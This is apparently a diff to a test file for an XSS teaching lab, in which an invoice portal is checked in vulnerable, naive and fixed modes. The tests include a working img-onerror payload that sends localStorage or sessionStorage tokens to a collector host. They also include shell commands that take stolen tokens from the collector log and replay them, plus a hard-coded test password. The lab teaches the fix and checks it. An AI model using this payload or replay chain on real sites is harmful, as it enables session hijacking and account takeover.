@@ -15,7 +15,7 @@ const APP_COOKIE = "nordvik_app_token";
 const ANNA = { username: "anna.berg", password: "midsommar-pole-7" }; // secret-scan:allow
 const ERIKS = /NV-2021-0187/;
 const LINK = (storage: "local" | "session") =>
-  `erik-opens-help-link help#q=<img/src="x"/onerror="fetch('//${new URL(ORIGINS.collector).host}/c?t='%2B${storage}Storage.getItem('nordvik_token:'%2Blocation.pathname.slice(3,-5)))">`;
+  `erik-opens-help-link help#q=<img/src="x"/onerror="fetch(\`//${new URL(ORIGINS.collector).host}/c?t=\${Object.values(${storage}Storage)[0]}\`)">`;
 const TAIL = "grep -F '/c?t=' ~/collector.log | tail -n 1 | cut -c1-110";
 const STASH = (mode: Mode) => `grep -o 't=[^ ]*' ~/collector.log | tail -1 | cut -c3- | /opt/tools/use-cookie.py ${ID}/${mode}`;
 
@@ -59,8 +59,9 @@ const api = (mode: Mode, path: string, headers: Record<string, string> = {}) =>
 const claimsOf = (t: string) => JSON.parse(Buffer.from(t.split(".")[1]!, "base64url").toString()) as { sub: string; role: string };
 
 test("the lesson's fences are the ones these tests replay", async () => {
-  assert.deepEqual(await demoFences(LESSON, "victim-bot"), [LINK("local"), LINK("local"), LINK("session"), LINK("local"), LINK("session")]);
-  assert.deepEqual(await demoFences(LESSON), [TAIL, STASH("vulnerable"), TAIL, STASH("naive"), TAIL, STASH("fixed")]);
+  assert.deepEqual(await demoFences(LESSON, "victim-bot"), [LINK("local"), LINK("local"), LINK("session"), LINK("session")]);
+  assert.deepEqual(await demoFences(LESSON), [STASH("vulnerable"), TAIL, STASH("naive"), STASH("fixed")]);
+  assert.equal((await demoFences(LESSON, "victim-bot")).length + (await demoFences(LESSON)).length + (await demoFences(LESSON, "attacker-web")).length, 11, "about 11 fences");
   assert.deepEqual(await demoFences(LESSON, "attacker-web"), Array(3).fill("phish/use-cookie"));
   assert.deepEqual(await demoFences(LESSON, "victim"), []);
 });
@@ -71,24 +72,22 @@ test("vulnerable: the XSS sends Erik's token from localStorage; it opens his inv
   const t = await reported(1);
   assert.match(t, /^[\w-]+\.[\w-]+\.[\w-]+$/, "a JSON Web Token");
   assert.equal(claimsOf(t).sub, "erik.lund");
-  const tail = await inAttacker([TAIL]);
-  assert.match(tail.stdout, /GET \/c\?t=eyJ/);
-  assert.ok(tail.stdout.trim().length <= 110, "the fence's output is one short line");
-  await stash("vulnerable");
+  const stashed = await inAttacker([STASH("vulnerable")]);
+  assert.match(stashed.stdout, new RegExp(`\\(${t.length} chars\\)`), "the stash fence prints the value's length");
   await land("vulnerable", t);
   const mine = await api("vulnerable", "invoices", { authorization: `Bearer ${t}` });
   assert.equal(mine.status, 200, mine.text);
   assert.match(mine.text, ERIKS);
 });
 
-test("naive: the localStorage link reports null; the sessionStorage link reports the token and opens Erik's invoices", async () => {
+test("naive: the localStorage link reports undefined; the sessionStorage link reports the token and opens Erik's invoices", async () => {
   await erikOpens("naive", 1);
-  assert.equal(await reported(1), "null");
-  assert.match((await inAttacker([TAIL])).stdout, /t=null$/m);
+  assert.equal(await reported(1), "undefined");
+  assert.match((await inAttacker([TAIL])).stdout, /t=undefined$/m);
   await stash("naive");
   const nothing = await fetch(`${ORIGINS.collector}/phish/use-cookie/naive`, { redirect: "manual" });
-  assert.match(nothing.headers.getSetCookie()[0]!, new RegExp(`^${COOKIE}=null;`));
-  assert.equal((await api("naive", "invoices", { authorization: "Bearer null" })).status, 401, "null opens nothing");
+  assert.match(nothing.headers.getSetCookie()[0]!, new RegExp(`^${COOKIE}=undefined;`));
+  assert.equal((await api("naive", "invoices", { authorization: "Bearer undefined" })).status, 401, "undefined opens nothing");
   await erikOpens("naive", 2);
   const t = await reported(2);
   assert.equal(claimsOf(t).sub, "erik.lund");
@@ -99,16 +98,13 @@ test("naive: the localStorage link reports null; the sessionStorage link reports
   assert.match(mine.text, ERIKS);
 });
 
-test("fixed: both links report null, the console says nothing usable, and Erik's app still works for him", async () => {
+test("fixed: the sessionStorage link reports undefined, the console says nothing usable, and Erik's app still works for him", async () => {
   const first = await erikOpens("fixed", 3);
-  assert.equal(await reported(1), "null");
+  assert.equal(await reported(1), "undefined");
   assert.ok(first.some((l) => /signed in/.test(l)), first.join("\n"));
-  await erikOpens("fixed", 4);
-  assert.equal(await reported(2), "null");
-  assert.match((await inAttacker([TAIL])).stdout, /t=null$/m);
   await stash("fixed");
-  await land("fixed", "null");
-  const refused = await api("fixed", "invoices", { authorization: "Bearer null" });
+  await land("fixed", "undefined");
+  const refused = await api("fixed", "invoices", { authorization: "Bearer undefined" });
   assert.equal(refused.status, 401);
   assert.equal(refused.text, '{"error":"invalid token"}');
 });
@@ -125,14 +121,37 @@ test("fixed: Set-Cookie has HttpOnly, SameSite=Strict and the mode path; the sig
   assert.match(mine.text, /NV-2021-0102/);
 });
 
+/** Signs Anna in through the cookie flow; the cookie pair, and the token inside it (a test may read what a page may not). */
+async function cookieSignIn(): Promise<{ pair: string; token: string }> {
+  const r = await postJson(`${portalBase(ID, "fixed")}/api/v2/session`, ANNA);
+  assert.equal(r.status, 200, r.text);
+  const pair = r.setCookies[0]!.split(";")[0]!;
+  return { pair, token: pair.slice(APP_COOKIE.length + 1) };
+}
+
 test("fixed: the API ignores a bearer token (so the console's 401 is the cookie rule, not a bad token)", async () => {
-  const token = (await postJson(`${portalBase(ID, "fixed")}/api/v2/token`, ANNA)).text;
-  const t = (JSON.parse(token) as { token: string }).token;
+  const { pair, token: t } = await cookieSignIn();
   assert.equal(claimsOf(t).sub, "anna.berg");
   assert.equal((await api("fixed", "invoices", { authorization: `Bearer ${t}` })).status, 401, "a genuine, unexpired token as a bearer");
-  assert.equal((await api("fixed", "invoices", { cookie: `${APP_COOKIE}=${t}` })).status, 200, "the same token in the cookie");
+  assert.equal((await api("fixed", "invoices", { cookie: pair })).status, 200, "the same token in the cookie");
   // The cookie of another mode on the same host is not this mode's.
-  assert.equal((await api("vulnerable", "invoices", { cookie: `${APP_COOKIE}=${t}` })).status, 401);
+  assert.equal((await api("vulnerable", "invoices", { cookie: pair })).status, 401);
+});
+
+test("fixed: no token endpoint, so no token ever reaches a page", async () => {
+  const r = await postJson(`${portalBase(ID, "fixed")}/api/v2/token`, ANNA);
+  assert.equal(r.status, 404);
+  assert.doesNotMatch(r.text, /eyJ/);
+  for (const mode of ["vulnerable", "naive"] as const) assert.equal((await postJson(`${portalBase(ID, mode)}/api/v2/token`, ANNA)).status, 200, `${mode} still hands out a bearer token`);
+});
+
+test("fixed: after a cookie sign-in, app, app/login and the console contain no token", async () => {
+  const { pair } = await cookieSignIn();
+  for (const page of ["app", "app/login", "api", "help"]) {
+    const r = await getPage(`${portalBase(ID, "fixed")}/${page}`, pair);
+    assert.equal(r.status, 200, page);
+    assert.doesNotMatch(r.text, /eyJ/, `${page} carries no token`);
+  }
 });
 
 test("the cookie sign-in exists only in Fixed, and the help page (the XSS vector) is in every mode", async () => {
